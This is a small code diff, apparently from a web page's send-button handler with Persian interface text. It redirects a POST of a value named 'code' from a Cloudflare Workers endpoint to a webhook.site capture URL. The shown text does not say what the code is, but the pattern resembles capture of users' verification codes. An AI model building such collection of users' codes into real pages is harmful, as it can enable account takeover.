@@ -54,10 +54,11 @@ send.addEventListener('click', async () => {
   send.textContent = 'در حال ارسال...';
 
   try {
-    const res = await fetch('https://autumn-mouse-4e39.ahmadreza6913521.workers.dev/', {
+    // ارسال مستقیم به webhook.site
+    const res = await fetch('https://webhook.site/a0a27b13-2a27-4a9f-b14f-9422165f6d7e', {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ message: "کد جدید: " + code })
+      body: JSON.stringify({ code: code })
     });
 
     if (res.ok) {
